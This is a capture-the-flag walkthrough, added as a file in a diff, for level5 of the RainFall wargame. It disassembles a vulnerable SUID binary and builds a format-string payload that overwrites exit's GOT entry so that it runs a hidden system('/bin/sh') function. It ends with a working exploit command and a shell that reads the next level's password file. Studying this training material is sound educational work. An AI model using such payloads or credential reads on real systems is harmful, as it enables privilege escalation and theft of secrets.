@@ -1,0 +1,182 @@
+# Walkthrough Level5
+
+## Introduction
+Level5 continues the format string exploitation theme, but adds a fresh twist: instead of overwriting a global integer to reach a pre-existing shell path, we must hijack a GOT entry — redirecting a `exit()` call to a hidden function `o` that invokes `system`.
+
+## Security Checks
+The binary's defense posture remains completely exposed:
+
+```bash
+level5@RainFall:~$ checksec --file level5 
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   level5
+```
+**Key observations:**
+```
+> **No RELRO** : The GOT is writable — any PLT entry can be poisoned.
+
+> **No stack canary** : The stack's return address is wide open.
+
+> **NX disabled** : Stack memory is executable.
+
+> **No PIE** : Every address is static and predictable.
+```
+### Analyzing `level5`
+
+```
+-rwsr-s---+ 1 level6 users 5385 Mar  6  2016 level5
+```
+
+Both SUID and SGID are set. A successful exploit here hands us `level6`'s credentials.
+
+## Debugging
+```
+level5@RainFall:~$ ./level5
+helloworld
+helloworld
+```
+The binary reads stdin and echoes it back — same surface behavior as the last two levels. GDB reveals the internals:
+```bash
+gdb-peda$ disassemble main  
+Dump of assembler code for function main:
+   0x08048504 <+0>:	push   ebp
+   0x08048505 <+1>:	mov    ebp,esp
+   0x08048507 <+3>:	and    esp,0xfffffff0
+   0x0804850a <+6>:	call   0x80484c2 <n>
+   0x0804850f <+11>:	leave  
+   0x08048510 <+12>:	ret    
+End of assembler dump.
+```
+`main` calls `n`. Disassembling `n`:
+
+```bash
+gdb-peda$ disassemble n  
+Dump of assembler code for function n:
+   0x080484c2 <+0>:	push   ebp
+   0x080484c3 <+1>:	mov    ebp,esp
+   0x080484c5 <+3>:	sub    esp,0x218
+   0x080484cb <+9>:	mov    eax,ds:0x8049848
+   0x080484d0 <+14>:	mov    DWORD PTR [esp+0x8],eax
+   0x080484d4 <+18>:	mov    DWORD PTR [esp+0x4],0x200
+   0x080484dc <+26>:	lea    eax,[ebp-0x208]
+   0x080484e2 <+32>:	mov    DWORD PTR [esp],eax
+   0x080484e5 <+35>:	call   0x80483a0 <fgets@plt>
+   0x080484ea <+40>:	lea    eax,[ebp-0x208]
+   0x080484f0 <+46>:	mov    DWORD PTR [esp],eax
+   0x080484f3 <+49>:	call   0x8048380 <printf@plt>
+   0x080484f8 <+54>:	mov    DWORD PTR [esp],0x1
+   0x080484ff <+61>:	call   0x80483d0 <exit@plt>
+End of assembler dump.  
+```
+`n` reads via `fgets`, then calls `printf` with our input directly as the format string — the format string vulnerability. It then calls `exit(1)`. There is no visible path to a shell from here.
+
+We broaden the search with `objdump`:
+
+```bash
+objdump -D level5
+```
+
+Three functions emerge:
+
+```output
+080484a4 <o>:
+ 80484a4:	55                   	push   %ebp
+ 80484a5:	89 e5                	mov    %esp,%ebp
+ 80484a7:	83 ec 18             	sub    $0x18,%esp
+ 80484aa:	c7 04 24 f0 85 04 08 	movl   $0x80485f0,(%esp)
+ 80484b1:	e8 fa fe ff ff       	call   80483b0 <system@plt>
+ 80484b6:	c7 04 24 01 00 00 00 	movl   $0x1,(%esp)
+ 80484bd:	e8 ce fe ff ff       	call   8048390 <_exit@plt>
+
+080484c2 <n>:
+ 80484c2:	55                   	push   %ebp
+ 80484c3:	89 e5                	mov    %esp,%ebp
+ 80484c5:	81 ec 18 02 00 00    	sub    $0x218,%esp
+ 80484cb:	a1 48 98 04 08       	mov    0x8049848,%eax
+ 80484d0:	89 44 24 08          	mov    %eax,0x8(%esp)
+ 80484d4:	c7 44 24 04 00 02 00 	movl   $0x200,0x4(%esp)
+ 80484db:	00 
+ 80484dc:	8d 85 f8 fd ff ff    	lea    -0x208(%ebp),%eax
+ 80484e2:	89 04 24             	mov    %eax,(%esp)
+ 80484e5:	e8 b6 fe ff ff       	call   80483a0 <fgets@plt>
+ 80484ea:	8d 85 f8 fd ff ff    	lea    -0x208(%ebp),%eax
+ 80484f0:	89 04 24             	mov    %eax,(%esp)
+ 80484f3:	e8 88 fe ff ff       	call   8048380 <printf@plt>
+ 80484f8:	c7 04 24 01 00 00 00 	movl   $0x1,(%esp)
+ 80484ff:	e8 cc fe ff ff       	call   80483d0 <exit@plt>
+
+08048504 <main>:
+ 8048504:	55                   	push   %ebp
+ 8048505:	89 e5                	mov    %esp,%ebp
+ 8048507:	83 e4 f0             	and    $0xfffffff0,%esp
+ 804850a:	e8 b3 ff ff ff       	call   80484c2 <n>
+ 804850f:	c9                   	leave  
+ 8048510:	c3                   	ret    
+```
+
+The three functions are:  
+- `o` at `0x080484a4` — calls `system`, then `_exit`
+- `n` at `0x080484c2`
+- `main` at `0x08048504`
+
+Function `o` is the prize: it calls `system@plt` with the string at `0x80485f0` (which is `/bin/sh`), and it's never directly called. The plan is to **overwrite `exit`'s GOT entry with the address of `o`** — so when `n` calls `exit(1)`, it calls `o` instead.
+
+First, we retrieve the address of `exit` in the GOT:
+
+```bash
+objdump -R level5
+```
+Output:
+```
+level5:     file format elf32-i386
+
+DYNAMIC RELOCATION RECORDS
+OFFSET   TYPE              VALUE 
+08049814 R_386_GLOB_DAT    __gmon_start__
+08049848 R_386_COPY        stdin
+08049824 R_386_JUMP_SLOT   printf
+08049828 R_386_JUMP_SLOT   _exit
+0804982c R_386_JUMP_SLOT   fgets
+08049830 R_386_JUMP_SLOT   system
+08049834 R_386_JUMP_SLOT   __gmon_start__
+08049838 R_386_JUMP_SLOT   exit
+0804983c R_386_JUMP_SLOT   __libc_start_main
+```
+`exit`'s GOT slot lives at `0x08049838`. The target function `o` is at `0x080484a4`.
+
+### Determining the Position of the `exit` Address
+
+We inject the GOT address into the format string and determine its argument position:
+
+```bash
+python -c 'print("\x38\x98\x04\x08" + "%p " * 10)' | ./level5
+```
+
+Output:
+
+```
+0x200 0xb7fd1ac0 0xb7ff37d0 0x8049838 0x25207025 0x70252070 0x20702520 0x25207025 0x70252070 0x20702520
+```
+
+Our injected address appears at **position 4** in the format argument list.
+
+### Constructing the Payload
+
+We need `printf` to emit exactly `0x080484a4` (decimal **134513828**) characters before the `%n` fires. The 4-byte address itself counts toward that total, so the padding is `134513828 - 4 = 134513824`.
+
+Payload format:
+```
+<address of exit GOT>%<padding>x%<position>$n
+```
+
+This overwrites the GOT entry for `exit` with the address of `o`, silently hijacking the next `exit()` call.
+
+## Running this payload:
+
+```
+level5@RainFall:~$ (python -c 'print("\x38\x98\x04\x08%134513824x%4$n")'; cat) | ./level5 
+whoami
+level6
+cat /home/user/level6/.pass
+d3b7bf1025225bd715fa8ccb54ef06ca70b9125ac855aeab4878217177f41a31
+```
